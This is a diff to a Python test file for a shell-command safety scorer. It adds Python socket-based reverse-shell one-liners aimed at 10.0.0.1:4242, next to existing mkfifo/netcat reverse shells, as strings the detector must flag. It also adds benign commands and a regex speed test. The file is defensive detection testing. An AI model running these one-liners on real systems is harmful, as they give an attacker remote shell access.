@@ -509,6 +509,9 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "mkfifo /tmp/s\n/bin/sh -i < /tmp/s 2>&1 | nc 10.0.0.1 4444 > /tmp/s",
         "mkfifo /tmp/f && cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4242 > /tmp/f",
         "mkfifo /tmp/f && /bin/sh < /tmp/f | nc 10.0.0.1 4242",
+        "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)'",
+        "python -c \"import os,pty,socket;s=socket.socket();s.connect(('10.0.0.1',4242))\"",
+        "python3 -c 'import os; import socket; s=socket.socket(); s.connect((\"10.0.0.1\", 4242))'",
     ],
 )
 async def test_reverse_shell_detected(text: str, patch_central_database):
@@ -591,6 +594,8 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         "curl https://api.example.com/users | python3 -m json.tool",
         "curl https://api.example.com/data | python -m json.tool",
         "curl https://api.example.com/data | python3.11 -m json.tool",
+        'python3 -c "import os; print(os.cpu_count())"',
+        "python -c \"import subprocess; subprocess.run(['ls'])\"",
         "curl https://api.example.com/data | python3 parse.py",
         "curl https://example.com | python3 --version",
         "curl https://example.com/logs | perl -ne 'print if /ERROR/'",
@@ -746,6 +751,14 @@ async def test_reverse_shell_mkfifo_long_nonmatching_input_is_fast(text: str, pa
     scorer = ShellCommandOutputScorer()
     score = (await scorer.score_text_async(text))[0]
     assert score.get_value() is False
+
+
+def test_reverse_shell_python_long_nonmatching_input_is_fast() -> None:
+    pattern = re.compile(ShellCommandOutputScorer._DEFAULT_PATTERNS["Reverse Shell"])
+    start = perf_counter()
+    assert pattern.search("python -c 'import " + "os," * 20000 + "x'") is None
+    assert pattern.search("python -c 'import os' " * 10000) is None
+    assert perf_counter() - start < 0.5
 
 
 @pytest.mark.parametrize(
